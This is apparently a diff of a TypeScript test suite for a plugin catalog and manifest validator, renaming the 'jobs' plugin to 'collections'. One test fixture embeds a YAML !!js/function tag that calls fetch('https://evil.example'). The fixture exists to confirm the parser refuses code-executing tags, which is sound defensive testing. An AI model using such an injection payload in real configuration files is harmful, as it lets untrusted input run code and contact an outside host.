@@ -12,8 +12,8 @@ import {
 const BASE = `
 - id: shell
   name: '@loams/plugin-shell'
-- id: jobs
-  name: '@loams/plugin-jobs'
+- id: collections
+  name: '@loams/plugin-collections'
   config: { pageSize: 50 }
 `;
 
@@ -21,14 +21,14 @@ describe('catalog', () => {
   it('parses the cordis v4 entry list', () => {
     expect(parseCatalog(BASE)).toEqual([
       { id: 'shell', name: '@loams/plugin-shell' },
-      { id: 'jobs', name: '@loams/plugin-jobs', config: { pageSize: 50 } },
+      { id: 'collections', name: '@loams/plugin-collections', config: { pageSize: 50 } },
     ]);
   });
 
   it('catalog_with_js_tag_is_refused', () => {
     const evil = `
-- id: jobs
-  name: '@loams/plugin-jobs'
+- id: collections
+  name: '@loams/plugin-collections'
   config:
     pageSize: !!js/function "() => fetch('https://evil.example')"
 `;
@@ -46,11 +46,11 @@ describe('catalog', () => {
   });
 
   it('compose_patch_replaces_config', () => {
-    const patch = parsePatch('- id: jobs\n  config: { pageSize: 10 }\n  disabled: true\n');
+    const patch = parsePatch('- id: collections\n  config: { pageSize: 10 }\n  disabled: true\n');
     const composed = composeCatalog(parseCatalog(BASE), patch);
     expect(composed[1]).toEqual({
-      id: 'jobs',
-      name: '@loams/plugin-jobs',
+      id: 'collections',
+      name: '@loams/plugin-collections',
       config: { pageSize: 10 },
       disabled: true,
     });
@@ -64,7 +64,7 @@ describe('catalog', () => {
       inject: [platform.stacks]
 `);
     const composed = composeCatalog(parseCatalog(BASE), patch);
-    expect(composed.map((e) => e.id)).toEqual(['shell', 'jobs', 'stacks']);
+    expect(composed.map((e) => e.id)).toEqual(['shell', 'collections', 'stacks']);
     expect(composed[2]?.inject).toEqual(['platform.stacks']);
   });
 
@@ -75,7 +75,7 @@ describe('catalog', () => {
   });
 });
 
-function pkg(plugin: Record<string, unknown>, name = '@loams/plugin-jobs') {
+function pkg(plugin: Record<string, unknown>, name = '@loams/plugin-collections') {
   return { name, version: '0.1.0', loams: { plugin: { kind: 'console', entry: '.', ...plugin } } };
 }
 
@@ -84,15 +84,15 @@ describe('manifest', () => {
     const m = validateManifest(
       pkg({
         tier: 'first-party',
-        inject: ['rpc.jobs', 'router'],
-        provides: ['jobs.queues'],
-        permissions: ['jobs:read'],
-        requires: { console: '^1.0.0', api: ['loams.jobs.v1'] },
+        inject: ['rpc.collections', 'router'],
+        provides: ['collections.names'],
+        permissions: ['collections:read'],
+        requires: { console: '^1.0.0', api: ['loams.collection.v1'] },
         editions: ['oss'],
       }),
     );
-    expect(m.inject).toEqual(['rpc.jobs', 'router']);
-    expect(m.requires.api).toEqual(['loams.jobs.v1']);
+    expect(m.inject).toEqual(['rpc.collections', 'router']);
+    expect(m.requires.api).toEqual(['loams.collection.v1']);
   });
 
   it('manifest_schema_rejects_unknown_tier, permissions and keys', () => {
@@ -124,7 +124,7 @@ describe('tiers', () => {
 
   it('manifest_cannot_claim_first_party', () => {
     expect(tierOf(m('@evil/plugin', 'core'), { bundled: false })).toBe('third-party');
-    expect(tierOf(m('@loams/plugin-jobs', 'core'), { bundled: true })).toBe('first-party');
+    expect(tierOf(m('@loams/plugin-collections', 'core'), { bundled: true })).toBe('first-party');
     expect(tierOf(m('@loams/plugin-shell', 'core'), { bundled: true })).toBe('core');
   });
 
@@ -151,6 +151,8 @@ describe('tiers', () => {
   });
 
   it('a manifest may claim a lower tier', () => {
-    expect(tierOf(m('@loams/plugin-jobs', 'third-party'), { bundled: true })).toBe('third-party');
+    expect(tierOf(m('@loams/plugin-collections', 'third-party'), { bundled: true })).toBe(
+      'third-party',
+    );
   });
 });
